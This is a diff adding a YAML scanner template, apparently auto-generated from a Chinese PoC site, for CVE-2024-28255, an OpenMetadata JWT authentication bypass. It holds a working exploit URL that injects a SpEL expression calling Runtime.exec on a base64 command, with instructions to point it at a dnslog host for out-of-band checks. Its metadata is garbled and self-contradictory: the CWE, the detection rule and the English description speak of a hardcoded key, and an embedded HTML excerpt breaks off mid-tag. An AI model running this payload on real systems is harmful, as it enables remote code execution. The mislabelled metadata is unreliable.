@@ -1,0 +1,69 @@
+Id:
+VulnIde: 'vuln-Tss-4420'
+Name: 'OpenMetadata 中的身份验证绕过漏洞.poc'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/api/v1;v1%2fusers%2flogin/events/subscriptions/validation/condition/T(java.lang.Runtime).getRuntime().exec(new%20java.lang.String(T(java.util.Base64).getDecoder().decode(%22命令%22)))'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      其中命令需要通过命令+dnslog,再进行base64编码，如：nslookup www.baidu.com ==>bnNsb29rdXAgd3d3LmJhaWR1LmNvbQ== 或者nslookup xxxzhfqh.dnslog.pw ==>bnNsb29rdXAgeHh4emhmcWguZG5zbG9nLnB3%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: gt_baseline
+    Content: |-
+      
+    OobWaitMs: 10000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-321'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】OpenMetadata 中的身份验证绕过漏洞.poc
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="paragraphSpacing" content="relax"/%3E%3Ca name="OpenMetadata-中的身份验证绕过漏洞"%3E%3C/a%3E%3Ch1 id="1e542286"%3EOpenMetadata 中的身份验证绕过漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E更新时间：2024-04-13%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞编号：CVE-2024-28255%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞说明：OpenMetadata是一个统一的发现、观察和治理平台，由一个中央元数据存储库、深度派生和无缝团队协作支持。%3Ccode%3EJwtFilter%3C/code%3E通过要求和验证JWT令牌来处理API身份验证。当新请求进入时，将检查请求的路径是否包含在排除列表中。当请求的路径包含任何排除的端点时，过滤器将在不验证JWT的情况下返回。不幸的是，攻击者可以使用路径参数使任何路径包含任意字符串。例如，对%3Ccode%3EGET /api/v1;v1/users/login/events/subscriptions/validation/condition/111%3C/code%3E的请求将匹配排除的端点条件，因此将被处理而不验证JWT，从而允许攻击者绕过验证机制并达到任意端点，包括上述导致任意SpEL表达式注入的端点。当端点使用%3Ccode%3ESecurityContext.getUserPrincipal()%3C/code%3E时，这种绕过将无效，因为它将返回%3Ccode%3Enull%3C/code%3E并且将引发NPE。此问题可能导致身份验证绕过，并已在版本1.2.4中解决。建议用户升级。%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞特征：icon_hash="733091897"%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E验证脚本：HTTP%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EGET /api/v1;
+  
+  【判定依据】响应泄露密钥/敏感算法信息即判定。
+  【语料来源】xsssql（xsssql/aid-3195）
+Solution: |-
+  移除硬编码密钥，改用密钥管理服务；升级 JWT 等实现并校验算法白名单。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=103195
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: OpenMetadata 中的身份验证绕过漏洞.poc
+    Description: |
+      【语料描述】OpenMetadata 中的身份验证绕过漏洞.poc
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="paragraphSpacing" content="relax"/%3E%3Ca name="OpenMetadata-中的身份验证绕过漏洞"%3E%3C/a%3E%3Ch1 id="1e542286"%3EOpenMetadata 中的身份验证绕过漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E更新时间：2024-04-13%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞编号：CVE-2024-28255%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞说明：OpenMetadata是一个统一的发现、观察和治理平台，由一个中央元数据存储库、深度派生和无缝团队协作支持。%3Ccode%3EJwtFilter%3C/code%3E通过要求和验证JWT令牌来处理API身份验证。当新请求进入时，将检查请求的路径是否包含在排除列表中。当请求的路径包含任何排除的端点时，过滤器将在不验证JWT的情况下返回。不幸的是，攻击者可以使用路径参数使任何路径包含任意字符串。例如，对%3Ccode%3EGET /api/v1;v1/users/login/events/subscriptions/validation/condition/111%3C/code%3E的请求将匹配排除的端点条件，因此将被处理而不验证JWT，从而允许攻击者绕过验证机制并达到任意端点，包括上述导致任意SpEL表达式注入的端点。当端点使用%3Ccode%3ESecurityContext.getUserPrincipal()%3C/code%3E时，这种绕过将无效，因为它将返回%3Ccode%3Enull%3C/code%3E并且将引发NPE。此问题可能导致身份验证绕过，并已在版本1.2.4中解决。建议用户升级。%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞特征：icon_hash="733091897"%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E验证脚本：HTTP%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EGET /api/v1;
+      
+      【判定依据】响应泄露密钥/敏感算法信息即判定。
+      【语料来源】xsssql（xsssql/aid-3195）
+    Solution: |
+      移除硬编码密钥，改用密钥管理服务；升级 JWT 等实现并校验算法白名单。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Hardcoded Cryptographic Key (xsssql aid-3195)
+    Description: |
+      [Corpus] Hardcoded Cryptographic Key in the component described by the article (aid-3195). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove hardcoded keys and use a key management service; upgrade JWT implementations and enforce algorithm allowlists.
+    AffectedProducts: ""
